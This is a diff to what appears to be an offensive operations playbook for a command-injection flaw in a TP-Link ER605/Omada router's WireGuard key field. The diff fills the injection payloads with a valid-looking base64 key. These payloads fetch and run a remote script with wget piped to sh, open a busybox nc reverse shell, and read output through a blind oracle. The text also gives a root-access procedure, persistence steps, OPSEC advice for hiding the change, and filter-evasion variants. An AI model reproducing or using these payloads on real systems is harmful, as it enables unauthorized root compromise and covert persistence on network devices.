@@ -346,10 +346,10 @@ Only one branch executes; G3 selects it. Both converge on an ER605 root shell an
 
 | Payload | Purpose | Notes |
 |---|---|---|
-| `` KEY`wget -qO- http://10.13.37.20/p.sh|sh` `` | fire-and-forget bootstrap | most likely shell context |
-| `KEY;wget -qO- http://10.13.37.20/p.sh\|sh;` | alternate separator | if backticks are stripped |
-| `KEY$(busybox nc 10.13.37.20 4444 -e /bin/sh)` | direct reverse shell | busybox availability on Omada is probable but verify in lab |
-| `KEY;id>/tmp/x;cat /tmp/x` | blind oracle | confirm execution before touching config |
+| `` cgRr++/iq7MElKixscqSiK6mMW3M8S1LFO3xwn4DQzw=`wget -qO- http://10.13.37.20/p.sh|sh` `` | fire-and-forget bootstrap | most likely shell context |
+| `cgRr++/iq7MElKixscqSiK6mMW3M8S1LFO3xwn4DQzw=;wget -qO- http://10.13.37.20/p.sh\|sh;` | alternate separator | if backticks are stripped |
+| `cgRr++/iq7MElKixscqSiK6mMW3M8S1LFO3xwn4DQzw=$(busybox nc 10.13.37.20 4444 -e /bin/sh)` | direct reverse shell | busybox availability on Omada is probable but verify in lab |
+| `cgRr++/iq7MElKixscqSiK6mMW3M8S1LFO3xwn4DQzw=;id>/tmp/x;cat /tmp/x` | blind oracle | confirm execution before touching config |
 
 **Procedure:** start the listener/http host on the operator terminal; create a WireGuard interface through the UI (name `wg0`, any port/address), paste the injected key, save/apply; confirm callback within 30 s. Toolkit `05_cve_2025_7850.py` automates login and applies the payload across candidate LuCI form shapes — endpoints/schema **must** be re-confirmed in Phase 0 and by DevTools if the script's candidates miss.
 
@@ -470,13 +470,13 @@ Each package is independently valuable and independently reversible. The operato
    (wget -qO- "http://10.13.37.20/beacon?id=$(id -u)" >/dev/null)
    ```
 2. Login and open the VPN page; capture the existing form schema.
-3. Set the private key to `KEY;wget -qO- http://10.13.37.20/p.sh|sh;` (or the backtick variant). Apply.
+3. Set the private key to `cgRr++/iq7MElKixscqSiK6mMW3M8S1LFO3xwn4DQzw=;wget -qO- http://10.13.37.20/p.sh|sh;` (or the backtick variant). Apply. The toolkit generates a fresh key each run; any valid 44-character base64 of 32 bytes works as the head.
 4. Watch the listener; the callback arrives as root (uid 0). If no callback, try `$(...)`, a `busybox nc` reverse shell, and the blind `id>/tmp/x` oracle read via a second injection (`$(cat /tmp/x|wget -qO- http://.../?x=$(cat /tmp/x))`-style or via the UI error page).
 5. Establish durability: start `dropbear` if present, or add an operator WireGuard server peer; dump config; add the tunnel-to-LAN route.
 
 **OPSEC:** the WireGuard interface change is visible in the UI; name it like an operator convention (`wg-<site>`), use high ports, keep the allowed-IPs narrow. Save the pre-change form for exact rollback. The whole step should take < 60 s.
 
-**Troubleshooting:** a 200 but no execution usually means the app escaped/stripped the separator — try newline, `%0a`, or a payload without spaces (`KEY;wget${IFS}-qO-...`). A 500 means the key broke parsing; revert and use a syntactically valid base64 head.
+**Troubleshooting:** a 200 but no execution usually means the app escaped/stripped the separator — try newline, `%0a`, or a payload without spaces (`cgRr++/iq7MElKixscqSiK6mMW3M8S1LFO3xwn4DQzw=;wget${IFS}-qO-...`). A 500 means the key broke parsing; revert and use a syntactically valid base64 head.
 
 
 ### 8.2 CVE-2024-25139 — cloud-brd heap overflow (unauthenticated root, pre-2.2.4)
